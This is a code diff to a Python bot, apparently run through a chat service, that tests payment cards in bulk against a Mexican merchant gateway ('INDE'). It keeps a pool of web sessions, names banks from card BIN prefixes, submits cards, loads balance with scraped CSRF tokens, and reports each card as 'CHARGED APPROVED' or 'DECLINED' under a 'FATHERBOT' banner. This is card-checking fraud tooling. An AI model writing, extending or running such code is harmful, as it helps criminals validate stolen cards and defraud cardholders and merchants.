@@ -1,3 +1,4 @@
+import json
 import logging
 import os
 import random
@@ -22,7 +23,6 @@ logging.basicConfig(
 )
 logger = logging.getLogger(__name__)
 
-# Prefijos BIN frecuentes (6-8 dígitos) para identificar banco y tipo
 BIN_PREFIXES = {
     "557910": "BANCO SANTANDER MEXICO DEBIT 🇲🇽",
     "520416": "BANCO SANTANDER MEXICO 🇲🇽",
@@ -75,10 +75,12 @@ class ParkINDEMassBot:
                 s.get(DOMAIN, timeout=10)
             except Exception:
                 pass
+            ua = "Mozilla/5.0 (Linux; Android 10)"
             self.pool.append(
                 {
                     "idx": i,
                     "sesion": s,
+                    "uas": [ua, "Chrome/Windows"],
                     "lastuse": time.time(),
                 }
             )
@@ -137,8 +139,8 @@ class ParkINDEMassBot:
         if not acct:
             return {
                 "estado_oper": "error",
-                "mensaje_servicio": "Pool agotado.",
-                "duracion_seg": 0.0,
+                "mensaje_servicio": "Pool agotado",
+                "tiempo_real_duran": "00.00",
                 "tarjetacuatro": ult4,
                 "monto": importe,
                 "banco": banco,
@@ -200,7 +202,7 @@ class ParkINDEMassBot:
                 r_tarjeta.text[:120].replace("\n", " "),
             )
 
-            # 3. CARGA DE SALDO
+            # 3. CARGA DE SALDO (OBTENIENDO TOKEN VIGENTE EN /balance)
             resp_balance_page = sesion.get(f"{DOMAIN}/balance", timeout=15)
             csrf_token_final = (
                 self._extract_csrf(resp_balance_page.content) or csrf_token_add
@@ -247,12 +249,12 @@ class ParkINDEMassBot:
             base_msg = rep_msg if rep_msg else str(exep)
             rep_msg = f"{base_msg}, falló el escaneo."
 
-        duracion_segundos = round(time.time() - ini_tiempo, 2)
+        duracion_segundos = f"{time.time() - ini_tiempo:05.2f}"
 
         return {
             "estado_oper": status,
             "mensaje_servicio": rep_msg,
-            "duracion_seg": duracion_segundos,
+            "tiempo_real_duran": duracion_segundos,
             "tarjetacuatro": ult4,
             "monto": importe,
             "banco": banco,
@@ -296,50 +298,41 @@ user_selected_amount = {}
 #####################################################
 
 
-def _formatear_tiempo(segundos):
-    try:
-        val = float(segundos)
-        return f"{val:05.2f} s"
-    except Exception:
-        return "00.00 s"
-
-
 def construir_salida_grafica(detalles_generales, etiqueta_origen):
     estado = detalles_generales.get("estado_oper")
     if estado == "success":
-        encabezado = "🟢 TRANSACCIÓN · CHARGED APPROVED"
-        estado_txt = "APPROVED"
+        emoji = "🟢"
+        status_text = "CHARGED SUCCESS"
+        estado_label = "APPROVED"
     elif estado == "failed":
-        encabezado = "🔴 TRANSACCIÓN · CHARGED FAILED"
-        estado_txt = "DECLINED"
+        emoji = "🔴"
+        status_text = "CHARGED FAILED"
+        estado_label = "DECLINED"
     else:
-        encabezado = "🟡 TRANSACCIÓN · CHARGED PENDING"
-        estado_txt = "UNKNOWN"
+        emoji = "🟡"
+        status_text = "PENDING"
+        estado_label = "UNKNOWN"
 
-    mensaje_op = (
-        detalles_generales.get("mensaje_servicio", "Sin respuesta")
-        .replace("\n", " ")
-        .strip()
-    )
-    tiempo = _formatear_tiempo(detalles_generales.get("duracion_seg", 0))
+    mensaje_op = detalles_generales.get("mensaje_servicio", "").replace('"', "")
+    tiempo = detalles_generales.get("tiempo_real_duran", "00.00")
     monto = detalles_generales.get("monto", 50)
     banco = detalles_generales.get("banco") or detectar_banco_por_bin(
         etiqueta_origen
     )
 
-    return (
-        f"{encabezado}\n"
-        f"━━━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"💳 Tarjeta: {etiqueta_origen}\n"
-        f"💰 Importe: ${monto} MXN\n"
-        f"🏦 Banco: {banco}\n"
-        f"🌐 Gateway: INDE\n"
-        f"⏰ Tiempo: {tiempo}\n"
-        f"📡 Estado: {estado_txt}\n"
-        f"📇 Respuesta: {mensaje_op}\n\n"
-        f"━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"   🗯 G.T.A THE FATHERBOT 🗯"
-    )
+    return f"""{emoji} TRANSACCIÓN · {status_text}
+━━━━━━━━━━━━━━━━━━━━━━
+
+💳 Tarjeta: {etiqueta_origen}
+💰 Importe: ${monto} MXN
+🏦 Banco: {banco}
+🌐 Gateway: INDE
+⏰ Tiempo: {tiempo} s
+📡 Estado: {estado_label}
+📇 Respuesta: {mensaje_op}
+
+━━━━━━━━━━━━━━━━━━━━━━
+   🗯 G.T.A THE FATHERBOT 🗯"""
 
 
 ############################################################
